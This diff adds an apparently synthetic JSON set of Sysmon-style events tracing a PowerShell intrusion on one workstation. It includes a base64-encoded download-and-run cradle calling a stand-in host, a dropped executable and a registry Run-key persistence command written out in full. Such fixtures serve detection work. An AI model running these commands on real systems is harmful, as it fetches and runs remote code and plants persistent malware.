@@ -1,0 +1,69 @@
+[
+  {
+    "EventID": 1,
+    "EventType": "ProcessCreate",
+    "UtcTime": "2026-12-06 14:12:03.412",
+    "Computer": "WS-FIN-042.corp.example",
+    "User": "CORP\\j.miller",
+    "ProcessId": 6840,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -NoP -NonI -W Hidden -ExecutionPolicy Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB0AGUAbABlAG0AZQB0AHIAeQAtAHUAcABkAGEAdABlAC4AZQB4AGEAbQBwAGwAZQAvAHMAdABhAGcAZQAxAC4AcABzADEAJwApAA==",
+    "ParentProcessId": 4120,
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "ParentCommandLine": "cmd.exe /c powershell.exe -NoP -NonI -W Hidden -ExecutionPolicy Bypass -EncodedCommand ...",
+    "Hashes": "SHA256=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08,MD5=098f6bcd4621d373cade4e832627b4f6"
+  },
+  {
+    "EventID": 22,
+    "EventType": "DnsQuery",
+    "UtcTime": "2026-12-06 14:12:04.105",
+    "Computer": "WS-FIN-042.corp.example",
+    "User": "CORP\\j.miller",
+    "ProcessId": 6840,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "QueryName": "cdn-telemetry-update.example",
+    "QueryStatus": "0",
+    "QueryResults": "::ffff:198.51.100.42;"
+  },
+  {
+    "EventID": 3,
+    "EventType": "NetworkConnect",
+    "UtcTime": "2026-12-06 14:12:04.289",
+    "Computer": "WS-FIN-042.corp.example",
+    "User": "CORP\\j.miller",
+    "ProcessId": 6840,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "Protocol": "tcp",
+    "Initiated": true,
+    "SourceIp": "10.20.14.42",
+    "SourcePort": 51432,
+    "DestinationIp": "198.51.100.42",
+    "DestinationHostname": "cdn-telemetry-update.example",
+    "DestinationPort": 443
+  },
+  {
+    "EventID": 11,
+    "EventType": "FileCreate",
+    "UtcTime": "2026-12-06 14:12:05.710",
+    "Computer": "WS-FIN-042.corp.example",
+    "User": "CORP\\j.miller",
+    "ProcessId": 6840,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "TargetFilename": "C:\\Users\\j.miller\\AppData\\Roaming\\Microsoft\\Updater\\svchost_helper.exe",
+    "Hashes": "SHA256=4b227777d4dd1fc61c6f884f48641d02b4d121d3fd328cb08b5531fcacdabf8a,MD5=e2fc714c4727ee9395f324cd2e7f331f,SHA1=356a192b7913b04c54574d18c28d46e6395428ab"
+  },
+  {
+    "EventID": 13,
+    "EventType": "RegistryValueSet",
+    "UtcTime": "2026-12-06 14:12:06.044",
+    "Computer": "WS-FIN-042.corp.example",
+    "User": "CORP\\j.miller",
+    "ProcessId": 7216,
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v TelemetryUpdater /t REG_SZ /d \"\\\"C:\\Users\\j.miller\\AppData\\Roaming\\Microsoft\\Updater\\svchost_helper.exe\\\" --silent\" /f",
+    "EventTypeDetail": "SetValue",
+    "TargetObject": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\TelemetryUpdater",
+    "Details": "\"C:\\Users\\j.miller\\AppData\\Roaming\\Microsoft\\Updater\\svchost_helper.exe\" --silent"
+  }
+]
